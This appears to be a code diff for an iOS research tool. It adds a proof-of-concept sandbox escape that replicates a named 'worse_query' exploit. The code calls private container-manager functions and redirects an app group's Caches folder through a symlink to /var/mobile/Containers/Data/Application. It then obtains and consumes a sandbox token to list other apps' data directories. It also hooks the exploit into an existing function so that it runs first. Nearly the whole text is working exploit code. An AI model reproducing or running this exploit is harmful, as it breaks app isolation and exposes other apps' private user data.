@@ -909,6 +909,7 @@ typedef void  (*cq_one)(void *);
 
 int sbx_container_tokens(void)
 {
+    { int pr = sbx_worse_query_poc(); if (pr > 0) return pr; }
     void *h = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW);
     if (!h) { sbx_log(@"bridge: containermanager dlopen failed"); return -1; }
     cq_noarg q_create = (cq_noarg)dlsym(h, "container_query_create");
@@ -1112,6 +1113,91 @@ static int wq_try(void *h, NSString *groupID, uint64_t cls, int useXpc)
                          error:NULL];
         sbx_log(@"wqtry: GRANTED listing=%lu", (unsigned long)dirs.count);
         return (int)dirs.count + 1;
+    }
+    return 0;
+}
+
+
+// ===== 严格照 forcequitOS/worse_query 复刻 =====
+// 函数名：container_query_operation_set_flags / container_query_operation_set_part
+// 顺序：class(7) → group_identifiers(xpc_string) → part(3) → flags → 建软链接 → get_single_result
+static int64_t wq_poc(NSString *group, NSString *target, int altFlags)
+{
+    NSFileManager *files = [NSFileManager defaultManager];
+    NSURL *groupRoot = [files containerURLForSecurityApplicationGroupIdentifier:group];
+    if (!groupRoot) return -1;
+    NSString *caches = [[groupRoot URLByAppendingPathComponent:@"Library/Caches"] path];
+    [files createDirectoryAtPath:[groupRoot.path stringByAppendingPathComponent:@"Library"]
+     withIntermediateDirectories:YES attributes:nil error:NULL];
+
+    void *mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
+    if (!mgr) return -2;
+
+    void *(*q_create)(void) = (void *(*)(void))dlsym(mgr, "container_query_create");
+    void  (*q_class)(void *, uint64_t) = (void (*)(void *, uint64_t))dlsym(mgr, "container_query_set_class");
+    void  (*q_ids)(void *, xpc_object_t) = (void (*)(void *, xpc_object_t))dlsym(mgr, "container_query_set_group_identifiers");
+    void  (*q_flags)(void *, uint64_t) = (void (*)(void *, uint64_t))dlsym(mgr, "container_query_operation_set_flags");
+    void  (*q_part)(void *, uint64_t) = (void (*)(void *, uint64_t))dlsym(mgr, "container_query_operation_set_part");
+    void *(*q_single)(void *) = (void *(*)(void *))dlsym(mgr, "container_query_get_single_result");
+    void  (*q_free)(void *) = (void (*)(void *))dlsym(mgr, "container_query_free");
+    char *(*c_tok)(void *) = (char *(*)(void *))dlsym(mgr, "container_copy_sandbox_token");
+    char *(*c_path)(void *) = (char *(*)(void *))dlsym(mgr, "container_copy_path");
+
+    sbx_log(@"wqpoc: flags=%p part=%p ids=%p single=%p tok=%p",
+            (void *)q_flags, (void *)q_part, (void *)q_ids, (void *)q_single, (void *)c_tok);
+    if (!q_create || !q_class || !q_ids || !q_flags || !q_part || !q_single || !c_tok) return -2;
+
+    void *q = q_create();
+    if (!q) return -3;
+    q_class(q, 7);
+    xpc_object_t ids = xpc_string_create(group.UTF8String);
+    q_ids(q, ids);
+    q_part(q, 3);
+    q_flags(q, altFlags ? 0x0000000800000000ULL : 0x0000008000000000ULL);
+    sbx_log(@"wqpoc: query built, alt=%d", altFlags);
+
+    [files removeItemAtPath:caches error:NULL];
+    if (![files createSymbolicLinkAtPath:caches withDestinationPath:target error:NULL]) {
+        q_free(q); return -4;
+    }
+    sbx_log(@"wqpoc: symlink %@ -> %@", caches, target);
+
+    void *res = q_single(q);
+    sbx_log(@"wqpoc: result=%p", res);
+    if (!res) { q_free(q); return -5; }
+    if (c_path) {
+        char *pp = c_path(res);
+        sbx_log(@"wqpoc: resolved=%s", pp ? pp : "(null)");
+        if (pp) free(pp);
+    }
+    char *tok = c_tok(res);
+    sbx_log(@"wqpoc: token=%p", tok);
+    if (!tok) { q_free(q); return -6; }
+    sbx_consume_fn consume = sbx_consume();
+    int64_t hd = consume ? consume(tok) : -1;
+    sbx_log(@"wqpoc: consume=%lld", (long long)hd);
+    free(tok);
+    q_free(q);
+    return hd;
+}
+
+static int sbx_worse_query_poc(void)
+{
+    NSString *target = @"/var/mobile/Containers/Data/Application";
+    NSArray *groups = @[@"group.3ea9199fd34d0f2d.1", @"group.3ea9199fd34d0f2d.2",
+                        @"group.3ea9199fd34d0f2d.3", @"group.3ea9199fd34d0f2d.4",
+                        @"group.3ea9199fd34d0f2d.5"];
+    for (int alt = 0; alt <= 1; alt++) {
+        for (NSString *g in groups) {
+            int64_t hd = wq_poc(g, target, alt);
+            sbx_log(@"wqpoc: alt=%d %@ -> %lld", alt, g, (long long)hd);
+            if (hd >= 0) {
+                NSArray *dirs = [[NSFileManager defaultManager]
+                                 contentsOfDirectoryAtPath:target error:NULL];
+                sbx_log(@"wqpoc: GRANTED listing=%lu", (unsigned long)dirs.count);
+                return (int)dirs.count + 1;
+            }
+        }
     }
     return 0;
 }
